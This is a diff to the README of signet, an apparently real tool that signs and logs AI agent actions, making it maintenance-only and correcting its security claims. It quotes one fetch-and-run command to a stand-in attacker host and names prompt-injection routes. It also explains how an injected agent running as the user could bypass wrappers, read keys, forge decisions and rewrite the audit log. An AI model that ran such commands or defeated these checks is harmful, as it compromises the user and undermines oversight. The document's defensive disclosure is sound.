@@ -9,6 +9,8 @@
 Cryptographic authorization delegation layer for local AI agents.
 Lightweight implementation of [South et al. "Authenticated Delegation and Authorized AI Agents" (MIT, 2025)](https://arxiv.org/abs/2501.09674).
 
+> **Status: frozen (maintenance-only).** signet receives security fixes and dependency updates only. No new features will be added, including the items that used to be on the [roadmap](#roadmap).
+
 <p align="center">
   <img src="demo/signet-demo.gif" alt="signet demo" width="720">
 </p>
@@ -19,13 +21,11 @@ Lightweight implementation of [South et al. "Authenticated Delegation and Author
 
 Local AI agents (Claude Code, Cursor, and friends) run with **your** full user privileges: your `.env`, your `~/.ssh`, your `~/.aws`, your shell. A single prompt injection — a malicious README, a poisoned issue comment, a compromised dependency — can turn a helpful agent into `curl attacker.com | sh` running as you.
 
-Sandboxes contain the blast radius. Policy engines decide yes/no. But neither answers the questions that matter after something goes wrong:
+Sandboxes contain the blast radius. Policy engines decide yes/no. signet adds signed delegation and a signed, hash-chained record of what was evaluated.
 
-- **Who** authorized this action, and **when**?
-- Was this decision **actually made** by the policy, or forged?
-- Has the log been **tampered with**?
+Each agent gets its own Ed25519 keypair. You issue signed delegation tokens defining what each agent may do, for how long, and how many times. Every request is signed with the agent's key; every decision is signed with your key; every log entry is hash-chained.
 
-signet answers these cryptographically. Each agent gets its own Ed25519 keypair. You issue signed delegation tokens defining what each agent may do, for how long, and how many times. Every request is signed by the agent; every decision is signed by you (or your policy); every log entry is hash-chained. The result is **non-repudiation for AI agent actions** — a property sandboxes and policy engines don't provide.
+These signatures do **not** protect against the main threat above. Your key (`~/.signet/user.key`), the agent keys, and the audit database all live under `~/.signet/`, and `signet eval` reads both your key and the agent's key from there. A prompt-injected agent running as your OS user can read the same files, so it can forge requests, decisions, and delegation tokens, and rewrite the audit log. The signatures only mean something if your key is kept somewhere the agent cannot read; signet does not provide that separation itself. See [Security model](#security-model).
 
 ## What this does
 
@@ -238,17 +238,17 @@ There is no independent external checkpoint, so the guarantee ends here. If you 
 On `signet activate`:
 1. `.env` files are encrypted with AES-256-GCM and moved to `~/.signet/vault/`
 2. Credential env vars are cleared from the process
-3. Agents cannot access credentials directly
+3. Agents are not handed credentials directly (this does not stop a process running as your user from decrypting the vault; see [Security model](#security-model))
 4. Approved credential use is temporarily injected per-command
 
 ## Security model
 
 ### What signet provides
 
-- **Credential isolation**: secrets at rest are AES-256-GCM encrypted; agents never see raw values — approved uses are injected per-command and scoped by `allowed_actions` / `max_uses`
-- **Non-repudiation**: every `ActionRequest` is signed with the agent's key, every `ActionDecision` with yours; neither side can forge or deny an interaction
+- **Credential isolation (at rest only)**: secrets at rest are AES-256-GCM encrypted, and approved uses are injected per-command and scoped by `allowed_actions` / `max_uses`. This encryption protects the files at rest, not against processes running as your OS user: the vault key is stored in `~/.signet/vault.key` without a passphrase, so any such process — including a prompt-injected agent — can read it and decrypt the vault. signet does not keep the vault key out of the agent's reach
+- **Signed requests and decisions (no non-repudiation)**: every `ActionRequest` is signed with the agent's key, every `ActionDecision` with yours. This does not give non-repudiation: `signet eval` reads both keys from `~/.signet/`, so any process running as your OS user — including a prompt-injected agent — can sign requests, decisions, and delegation tokens of its own. A signature only ties an action to you if your key is kept where the agent cannot read it, and signet does not provide that separation itself
 - **Replay protection**: requests carry a nonce; delegation tokens carry expiry, usage limits, and revocation
-- **Tamper-evident history**: the audit log is hash-chained and independently verifiable
+- **Tamper-evident history**: the audit log is hash-chained, and `signet log --verify` checks that the stored chain is internally consistent. It does not re-check the stored signatures and there is no external checkpoint, so a process running as your user can rewrite the log and recompute the chain ([details](#what-the-audit-log-does-and-does-not-guarantee))
 
 ### Attack classes covered by tests
 
@@ -258,7 +258,7 @@ The adversarial test suite (`test/security-edge-cases.test.ts`) exercises, among
 
 Be honest about what a trust layer is not:
 
-- **Not an OS sandbox.** Enforcement is cooperative (PATH wrappers, editor settings). An agent with unrestricted shell access could bypass wrappers — pair signet with OS-level sandboxing (containers, macOS Seatbelt) when you need containment. signet's contribution is *accountability*, not *confinement*.
+- **Not an OS sandbox.** Enforcement is cooperative (PATH wrappers, editor settings). An agent with unrestricted shell access could bypass wrappers — pair signet with OS-level sandboxing (containers, macOS Seatbelt) when you need containment. signet's contribution is a signed record, not *confinement* — and in the default setup that record can be forged by the agent (see above).
 - **Shell rules match text, not arguments.** A shell pattern is a glob over the whole command line joined with single spaces; `*` matches any characters, including spaces. signet does not parse flags or normalize spelling, so a `deny` or `ask` rule stops only the spellings it literally matches:
 
   | Rule | Matches | Does not match |
@@ -269,7 +269,7 @@ Be honest about what a trust layer is not:
 
   A command that misses a `deny` or `ask` rule is then checked against `allow`, so a broad rule such as `allow: "rm *"` lets the other spellings through. A trailing ` *` requires at least a space after the preceding word; list the bare command as its own rule if you need it. Keep `allow` rules narrow and rely on the default (no matching rule → deny) rather than on `deny` rules to block a dangerous command.
 - **Local, single-user trust model.** Your keypair is the root of trust; there is no remote IdP or OIDC federation.
-- **A compromised host is out of scope.** If the attacker already owns your user account, no local tool saves you.
+- **A compromised host is out of scope.** If the attacker already owns your user account, no local tool saves you. A prompt-injected agent running as your user is not a separate, smaller case: it can read `~/.signet/`, forge signatures, and rewrite the audit log as described above.
 
 ## Editor integrations
 
@@ -334,8 +334,8 @@ npm test
 | Target | Single agent | Enterprise | Browser | **Local dev** |
 | Setup | Config | Docker+IdP | SaaS | **`signet init`** |
 | Signatures | None | None | Partial | **All operations** |
-| Non-repudiation | No | No | No | **Yes** |
-| Multi-agent | No | Yes | No | **Planned** |
+| Non-repudiation | No | No | No | No (keys share your OS user; see [Security model](#security-model)) |
+| Multi-agent | No | Yes | No | No (not planned; frozen) |
 
 ## Tech Stack
 
@@ -375,10 +375,13 @@ npm test            # vitest, 492 tests
 - [x] UX: CLI, vault, adapters, templates
 - [x] Cursor adapter
 - [x] npm publication (`ai-signet`)
-- [ ] LLM-based natural language → structured permission auto-generation
-- [ ] OpenClaw adapter
-- [ ] Slack/webhook approval flow
-- [ ] W3C DID/VC integration (multi-agent)
+
+signet is frozen (maintenance-only). The following items were planned earlier and **will not be implemented**:
+
+- LLM-based natural language → structured permission auto-generation
+- OpenClaw adapter
+- Slack/webhook approval flow
+- W3C DID/VC integration (multi-agent)
 
 ## License
 
